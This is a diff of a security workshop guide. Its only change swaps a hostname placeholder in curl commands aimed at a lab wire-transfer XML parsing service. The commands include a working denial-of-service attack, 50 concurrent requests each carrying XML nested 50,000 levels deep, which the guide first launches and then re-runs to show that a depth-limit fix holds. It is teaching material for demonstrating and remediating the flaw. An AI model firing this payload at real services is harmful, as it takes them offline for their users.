@@ -291,7 +291,7 @@ First, confirm the app responds to a normal request. Run this in the *Terminal* 
 
 [source,bash,role=execute,subs=attributes+]
 ----
-curl -sk -X POST "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+curl -sk -X POST "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
   -H "Content-Type: text/xml" \
   -d "<msg><data>SWIFT-SETTLEMENT</data></msg>"
 ----
@@ -305,14 +305,14 @@ Now send 50 concurrent requests with deeply nested XML (50,000 levels each). Thi
 PAYLOAD=$(python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)")
 for i in $(seq 1 50); do
   curl -sk -o /dev/null --max-time 30 -X POST \
-    "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+    "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
     -H "Content-Type: text/xml" -d "$PAYLOAD" &
 done
 echo "Attack launched — waiting for all requests to complete..."
 wait
 echo "Done. Try a normal request now:"
 curl -sk -w "\nHTTP %{http_code}" -X POST \
-  "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+  "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
   -H "Content-Type: text/xml" -d "<msg>alive?</msg>"
 ----
 
@@ -637,13 +637,13 @@ If you ran the DoS attack before the remediation, you can now prove it no longer
 [source,bash,role=execute,subs=attributes+]
 ----
 echo "Normal request (should return JSON):"
-curl -sk -X POST "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+curl -sk -X POST "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
   -H "Content-Type: text/xml" \
   -d "<msg><data>SWIFT-SETTLEMENT</data></msg>"
 echo ""
 echo ""
 echo "Attack request (depth 300 — rejected by application limit):"
-curl -sk -X POST "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+curl -sk -X POST "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
   -H "Content-Type: text/xml" \
   -d "$(python3 -c "print('<a>'*300 + 'x' + '</a>'*300)")"
 ----
@@ -657,14 +657,14 @@ Now re-run the full burst attack:
 PAYLOAD=$(python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)")
 for i in $(seq 1 50); do
   curl -sk -o /dev/null --max-time 30 -X POST \
-    "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+    "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
     -H "Content-Type: text/xml" -d "$PAYLOAD" &
 done
 echo "Attack launched — waiting..."
 wait
 echo "Done. Normal request:"
 curl -sk -w "\nHTTP %{http_code}" -X POST \
-  "https://wire-transfer-svc-{user}-app.{openshift_cluster_ingress_domain}/api/swift/parse" \
+  "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
   -H "Content-Type: text/xml" -d "<msg>alive?</msg>"
 ----
 
